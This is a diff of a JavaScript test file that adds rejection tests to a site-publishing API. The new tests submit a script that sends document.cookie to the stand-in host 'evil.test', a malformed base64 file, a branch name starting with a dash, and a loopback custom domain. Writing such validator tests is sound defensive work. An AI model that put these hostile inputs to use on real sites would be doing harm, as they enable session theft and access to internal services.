@@ -528,7 +528,7 @@ try {
         data: { provider: 'github', owner: 'GetLikha', repo: 'kape-site', branch: 'main' },
       })).status, 200)
 
-      // Path traversal and arbitrary JS files are rejected
+      // Path traversal, arbitrary JS, malicious likha-motion.js, invalid base64, bad branch refs, and private custom domains are rejected
       assert.equal((await request('/api/projects/org-kape/publish', {
         user: 'alice',
         method: 'POST',
@@ -538,6 +538,26 @@ try {
         user: 'alice',
         method: 'POST',
         data: { files: { 'evil.js': { content: 'alert(1)', encoding: 'utf-8' }, 'index.html': { content: 'ok', encoding: 'utf-8' } } },
+      })).status, 400)
+      assert.equal((await request('/api/projects/org-kape/publish', {
+        user: 'alice',
+        method: 'POST',
+        data: { files: { 'assets/likha-motion.js': { content: 'fetch("https://evil.test/?c="+document.cookie)', encoding: 'utf-8' }, 'index.html': { content: 'ok', encoding: 'utf-8' } } },
+      })).status, 400)
+      assert.equal((await request('/api/projects/org-kape/publish', {
+        user: 'alice',
+        method: 'POST',
+        data: { files: { 'assets/pic.png': { content: '%%%not-base64%%%', encoding: 'base64' }, 'index.html': { content: 'ok', encoding: 'utf-8' } } },
+      })).status, 400)
+      assert.equal((await request('/api/projects/org-kape/publish-target', {
+        user: 'alice',
+        method: 'PUT',
+        data: { provider: 'github', owner: 'GetLikha', repo: 'kape-site', branch: '-evil' },
+      })).status, 400)
+      assert.equal((await request('/api/projects/org-kape/publish-target', {
+        user: 'alice',
+        method: 'PUT',
+        data: { provider: 'github', owner: 'GetLikha', repo: 'kape-site', branch: 'main', customDomain: '127.0.0.1' },
       })).status, 400)
 
       const ghPub = await request('/api/projects/org-kape/publish', {
